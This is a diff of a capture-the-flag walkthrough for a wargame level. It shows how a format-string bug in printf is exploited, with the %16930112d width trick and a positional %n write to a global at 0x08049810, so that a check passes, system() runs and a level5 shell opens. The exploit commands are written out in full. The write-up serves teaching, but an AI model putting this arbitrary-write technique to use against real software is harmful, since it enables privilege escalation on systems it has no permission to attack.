@@ -1,34 +1,36 @@
-1. Ran `./level4` with input `coucou` → program printed the input back.
-2. Started GDB with `gdb level4`.
-3. Ran `pdisas main` → saw `main` only calls a function `n`.
-4. Ran `pdisas n` → found `fgets()` reading input, a call to a function `p`,
-   and a check comparing a global variable against `0x1025544` (16930116)
-   before calling `system()`.
-5. Ran `pdisas p` → found `printf(buf)` called with no format string (user
-   input used directly as the format) — a format string vulnerability, same
-   class as `level3`.
-6. Tested `python -c 'print "BBBB"+" %x"*15' | ./level4` → found `"BBBB"`
-   (`0x42424242`) at the **12th** `%x` position, meaning the input buffer
-   sits at argument position 12 on the stack.
-7. Confirmed the target address: `python -c 'print "\x10\x98\x04\x08"+"%12$x"' | ./level4`
-   → printed back `8049810`, confirming the global variable's address
-   (`0x08049810`, little-endian) lands correctly at position 12.
-8. Tried the naive approach (padding with `"B"*16930112`) → impractical,
-   since generating/sending ~16.9 million bytes is too slow/heavy to be
-   usable.
-9. Used the `%<width>d` trick instead: a width specifier like `%16930112d`
-   makes `printf()` count as if it had printed that many characters, without
-   actually having to send that many bytes.
-10. Built the final payload combining the address, the width trick, and a
-    positional `%n`:
-    ```
-    python -c 'print "\x10\x98\x04\x08"+"%16930112d%12$n"' | ./level4
-    ```
-    - `\x10\x98\x04\x08` — address of the global variable (4 bytes)
-    - `%16930112d` — inflates the output count to `16930116` total
-      (4 address bytes + 16930112)
-    - `%12$n` — writes that count (`16930116` = `0x1025544`) into the
-      global variable at the address given in argument 12
-11. Ran the payload → the global variable matched `0x1025544`, the check in
-    `n` passed, and `system()` executed, spawning a shell.
-12. Got a shell with `level5` privileges.
+========================================
+level4 walkthrough
+========================================
+Goal: same as level3, but the value to write is huge (16930116), so use a width specifier.
+Bug:  printf(str) inside function p has no format string -> format-string vulnerability.
+Input position: argument 12 / variable address: 0x08049810 / needed value: 16930116 (0x1025544)
+
+
+-- STEP 1: Read n and p --
+[GDB]
+gdb level4
+pdisas main
+pdisas n
+pdisas p
+Note: n is fgets -> calls p -> if global == 0x1025544 system(). p is printf(str) (vulnerable).
+      variable address 0x08049810.
+
+
+-- STEP 2: Confirm input position (argument 12) --
+[shell]
+python -c 'print "BBBB"+" %x"*15' | ./level4
+python -c 'print "\x10\x98\x04\x08"+"%12$x"' | ./level4
+Note: BBBB shows at the 12th %x -> input is argument 12.
+      With the address first, %12$x prints 8049810 -> it lands at argument 12.
+
+
+-- STEP 3: Final payload --
+[shell]
+python -c 'print "\x10\x98\x04\x08"+"%16930112d%12$n"' | ./level4
+whoami
+Note: sending 16.9M B's is impractical -> %16930112d (width specifier) inflates the output
+      count without sending those bytes. 4 (address) + 16930112 = 16930116, written by %12$n.
+      Check passes -> system(). whoami -> level5.
+
+One-liner: "Same format-string bug as level3, but the target value is huge. A width specifier
+            %16930112d bumps the output count, and %12$n writes 16930116 into the global."
